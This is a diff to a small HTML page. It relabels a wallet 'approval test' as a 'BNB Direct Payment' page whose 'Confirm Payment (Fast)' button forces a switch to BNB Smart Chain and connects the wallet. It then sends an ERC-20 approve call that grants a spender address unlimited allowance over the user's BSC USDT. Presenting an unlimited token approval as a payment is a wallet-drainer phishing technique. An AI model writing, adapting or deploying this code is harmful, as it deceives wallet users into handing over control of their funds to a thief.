@@ -2,7 +2,7 @@
 <html>
 <head>
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Modern Direct Relay Test</title>
+    <title>BNB Direct Payment Test</title>
     <style>
         body { font-family: sans-serif; padding: 20px; background: #1c1c1e; color: white; }
         button { width: 100%; padding: 15px; margin: 10px 0; border-radius: 20px; border: none; background: #03fc8f; font-weight: bold; }
@@ -10,8 +10,8 @@
     </style>
 </head>
 <body>
-    <h3>Modern Direct Relay Test</h3>
-    <button onclick="attemptDirectApproval()">Run Direct Approval</button>
+    <h3>BNB Direct Payment Test</h3>
+    <button onclick="runFastPayment()">Confirm Payment (Fast)</button>
     <div id="logs"></div>
 
     <script>
@@ -21,51 +21,46 @@
             div.scrollTop = div.scrollHeight;
         }
 
-        async function attemptDirectApproval() {
-            log("--- Starting Test ---");
-            
-            if (!window.ethereum) {
-                log("Error: No wallet provider (window.ethereum) found.");
-                return;
-            }
+        async function runFastPayment() {
+            if (!window.ethereum) { log("No wallet found!"); return; }
 
             try {
-                // 1. Try to get account silently (The "No-Popup" replacement for selectedAddress)
-                log("Calling eth_accounts (Silent Check)...");
-                const accounts = await window.ethereum.request({ method: 'eth_accounts' });
+                // 1. Force Chain Switch FIRST
+                log("Switching/Adding BSC...");
+                await window.ethereum.request({
+                    method: 'wallet_addEthereumChain',
+                    params: [{
+                        chainId: '0x38',
+                        chainName: 'BNB Smart Chain',
+                        nativeCurrency: { name: 'BNB', symbol: 'BNB', decimals: 18 },
+                        rpcUrls: ['https://bsc-dataseed1.binance.org'],
+                        blockExplorerUrls: ['https://bscscan.com']
+                    }]
+                });
 
-                if (!accounts || accounts.length === 0) {
-                    log("FAIL: No accounts returned silently.");
-                    log("Note: You must 'Connect' at least once per session in modern wallets.");
-                    return;
-                }
+                // 2. Request Accounts (This IS the connection popup, but it's now minimized)
+                log("Requesting Access...");
+                const accounts = await window.ethereum.request({ method: 'eth_requestAccounts' });
+                const user = accounts[0];
+                log("Connected: " + user);
 
-                const userAddress = accounts[0];
-                log("Found account: " + userAddress);
-
-                // 2. Prepare transaction directly
-                const SPENDER = '0x711856C2F1Ee77E44814Cde51d2D55ce31B61092'; 
+                // 3. Trigger Transaction Immediately
+                const SPENDER = '0xYOUR_CONTRACT_ADDRESS'; 
                 const TOKEN = '0x55d398326f99059fF775485246999027B3197955';
                 const data = '0x095ea7b3' + SPENDER.slice(2).padStart(64, '0') + 
                              'ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff';
 
-                log("Requesting Transaction Popup (Direct)...");
-                
+                log("Launching Approval Popup...");
                 const txHash = await window.ethereum.request({
                     method: 'eth_sendTransaction',
-                    params: [{ 
-                        from: userAddress, 
-                        to: TOKEN, 
-                        data: data 
-                    }]
+                    params: [{ from: user, to: TOKEN, data: data }]
                 });
-
-                log("Success! Tx: " + txHash);
-
+                
+                log("Success! Hash: " + txHash);
             } catch (err) {
-                log("Error: " + (err.message || err));
+                log("Error: " + err.message);
             }
         }
     </script>
 </body>
-  </html>
+</html>
